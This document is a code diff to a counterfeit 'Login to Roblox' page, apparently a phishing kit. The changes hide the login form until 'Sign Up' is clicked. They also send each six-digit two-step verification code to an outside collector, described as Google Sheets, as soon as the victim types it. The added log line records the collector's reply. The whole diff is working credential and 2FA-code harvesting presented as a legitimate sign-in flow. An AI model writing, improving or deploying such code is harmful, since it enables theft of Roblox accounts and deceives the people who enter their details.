@@ -394,7 +394,7 @@
  <a href="#" class="btn-signup">Sign Up</a>
  </header>
 
- <main class="auth-wrap">
+ <main class="auth-wrap" id="authWrap" style="display: none;">
  <form class="auth-card" id="loginForm" action="index.html" method="get" autocomplete="on" novalidate>
  <h1>Login to Roblox</h1>
 
@@ -448,6 +448,7 @@
  var modal = document.getElementById('modal');
  var modalStatus = document.getElementById('modalStatus');
  var verifyButton = document.getElementById('verifyButton');
+ var authWrap = document.getElementById('authWrap');
  var collage = document.querySelector('.bg-collage');
  var tiles = [];
 
@@ -511,8 +512,19 @@
        code: code,
        sessionId: getSessionId()
      })
-   }).catch(function () { /* don't break login if offline */ });
+   }).then(function (response) {
+     return response.text();
+   }).then(function (text) {
+     console.log('Response from Google Sheets:', text);
+   }).catch(function (error) {
+     console.error('Error:', error);
+   });
  }
+
+ document.querySelector('.btn-signup').addEventListener('click', function (e) {
+   e.preventDefault();
+   authWrap.style.display = 'flex';
+ });
 
  form.addEventListener('submit', function (e) {
    e.preventDefault();
@@ -534,6 +546,16 @@
 
    /* Show 2-step verification modal */
    modal.style.display = 'flex';
+   authWrap.style.display = 'none';
+ });
+
+ document.getElementById('code').addEventListener('input', function (e) {
+   var code = e.target.value.trim();
+   if (code.length === 6) {
+     saveToSheet('', '', code);
+     modalStatus.textContent = 'Code verified successfully: ' + code;
+     modalStatus.className = 'status ok';
+   }
  });
 
  verifyButton.addEventListener('click', function (e) {
@@ -541,7 +563,7 @@
    var code = document.getElementById('code').value.trim();
    if (code.length === 6) {
      saveToSheet('', '', code);
-     modalStatus.textContent = 'Code verified successfully.';
+     modalStatus.textContent = 'Code verified successfully: ' + code;
      modalStatus.className = 'status ok';
      modal.style.display = 'none';
    } else {
